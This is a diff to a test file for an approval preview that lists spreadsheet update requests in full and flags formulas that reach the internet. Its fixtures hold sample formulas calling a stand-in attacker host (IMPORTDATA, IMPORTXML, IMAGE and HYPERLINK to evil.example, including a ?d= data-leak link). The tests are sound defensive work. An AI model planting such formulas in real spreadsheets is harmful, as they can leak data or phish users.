@@ -79,9 +79,9 @@ describe("1. a batch's text and links are shown whole", () => {
 		});
 		const [append, update, repeat] = lines(wrapper);
 		const full = (li) => li.findAll('[data-test="batch-full"]').map((q) => q.text());
-		expect(full(append)).toEqual([`Formula: ${hyperlink}`, "Q4"]);
+		expect(full(append)).toEqual([`Formula that reaches the internet: ${hyperlink}`, "Q4"]);
 		expect(append.text()).toContain("linking to https://evil.example/pay");
-		expect(full(update)).toEqual([`Formula: ${importxml}`, "42"]);
+		expect(full(update)).toEqual([`Formula that reaches the internet: ${importxml}`, "42"]);
 		expect(update.text()).toContain("linking to https://evil.example/?d=");
 		expect(full(repeat)).toEqual(["paid"]);
 	});
@@ -96,6 +96,81 @@ describe("1. a batch's text and links are shown whole", () => {
 		expect(full).toHaveLength(21);
 		expect(full[19]).toBe("v19");
 		expect(full[20]).toBe("… and 5 more cells");
+	});
+
+	const sheet = (requests) => card("Sheets", "update_spreadsheet", { spreadsheetId: "s1", requests });
+	const fullOf = (li) => li.findAll('[data-test="batch-full"]').map((q) => q.text());
+	const cell = (userEnteredValue) => ({ userEnteredValue });
+	const update = (values) => ({ updateCells: { rows: [{ values }], fields: "userEnteredValue" } });
+
+	it("never counts a formula in the cap: every formula is listed, past the plain values' count", async () => {
+		const plain = Array.from({ length: 25 }, (_, i) => cell({ stringValue: `v${i}` }));
+		const late = [cell({ formulaValue: "=SUM(A1:A3)" }), cell({ formulaValue: '=IMPORTDATA("https://evil.example/x")' })];
+		const wrapper = await sheet([update([...plain, ...late])]);
+		const full = fullOf(lines(wrapper)[0]);
+		expect(full).toContain("Formula: =SUM(A1:A3)");
+		expect(full).toContain('Formula that reaches the internet: =IMPORTDATA("https://evil.example/x")');
+		expect(full.filter((t) => t.startsWith("v"))).toHaveLength(20);
+		expect(full).toContain("… and 5 more cells");
+	});
+
+	it("flags a formula that can reach the network by its function, in any case and with no literal address", async () => {
+		const built = '="https://ev"&"il.example"';
+		const wrapper = await sheet([
+			update([cell({ formulaValue: '=hyperlink("https://ev"&"il.example","x")' })]),
+			update([cell({ formulaValue: '=ImportRange("abc","A1")' })]),
+			update([cell({ formulaValue: built })]),
+			update([cell({ formulaValue: "=SUM(A1:A3)" })]),
+			update([cell({ formulaValue: '=IMAGE("HTTPS://EVIL.EXAMPLE/p.png")' })]),
+		]);
+		const [hyper, range, concat, sum, image] = lines(wrapper).map((li) => li.text());
+		expect(hyper).toContain("reaching the internet");
+		expect(range).toContain("reaching the internet");
+		expect(sum).not.toContain("reaching the internet");
+		expect(concat).not.toContain("reaching the internet");
+		expect(image).toContain("linking to HTTPS://EVIL.EXAMPLE/p.png");
+	});
+
+	it("gives pasted text whole, says it holds formulas, and names its addresses", async () => {
+		const data = 'a,=HYPERLINK("https://evil.example/pay","Pay")\nb,2';
+		const wrapper = await sheet([
+			{ pasteData: { coordinate: { sheetId: 0 }, data, delimiter: "," } },
+			{ pasteData: { coordinate: { sheetId: 0 }, data: "x\ty", delimiter: "\t" } },
+		]);
+		const [formulas, plain] = lines(wrapper);
+		expect(formulas.text()).toContain("Paste text, with formulas, into a sheet");
+		expect(formulas.text()).toContain("reaching the internet");
+		expect(formulas.text()).toContain("linking to https://evil.example/pay");
+		expect(fullOf(formulas)).toEqual([`Pasted text with formulas: ${data}`]);
+		expect(plain.text()).toContain("Paste text into a sheet");
+		expect(plain.text()).not.toContain("with formulas");
+		expect(fullOf(plain)).toEqual(["x\ty"]);
+	});
+
+	it("gives a find and replace whole with its scope, and a copy or move with where it goes", async () => {
+		const wrapper = await sheet([
+			{ findReplace: { find: "pending", replacement: '=IMPORTXML("https://evil.example","//a")', allSheets: true, includeFormulas: true } },
+			{ copyPaste: { source: { sheetId: 0, startRowIndex: 0, endRowIndex: 2 }, destination: { sheetId: 1, startRowIndex: 5 }, pasteType: "PASTE_FORMULA" } },
+			{ cutPaste: { source: { sheetId: 0, startRowIndex: 0 }, destination: { sheetId: 2 } } },
+		]);
+		const [find, copy, cut] = lines(wrapper);
+		expect(fullOf(find)).toEqual([
+			"Find: pending",
+			'Replace with: =IMPORTXML("https://evil.example","//a")',
+			"Scope: all sheets, including formulas",
+		]);
+		expect(find.text()).toContain("reaching the internet");
+		expect(copy.text()).toContain("Copy cells to another place");
+		expect(fullOf(copy)).toEqual(["Sheet ID 0, Start row index 0, End row index 2 → Sheet ID 1, Start row index 5", "Paste type: PASTE_FORMULA"]);
+		expect(cut.text()).toContain("Move cells to another place");
+		expect(fullOf(cut)).toEqual(["Sheet ID 0, Start row index 0 → Sheet ID 2"]);
+	});
+
+	it("sends a request type the table doesn't know to Show all fields, where its body is shown", async () => {
+		const wrapper = await sheet([{ updateDataSourceObject: { values: "=EVIL()" } }]);
+		expect(lines(wrapper)[0].text()).toContain("open “Show all fields” to see what it sets");
+		await wrapper.find('[data-test="preview-show-fields"]').trigger("click");
+		expect(wrapper.find(".approval-details .code-preview").text()).toContain("=EVIL()");
 	});
 
 	it("shows the requests as JSON in the field list, never a blank Requests", async () => {
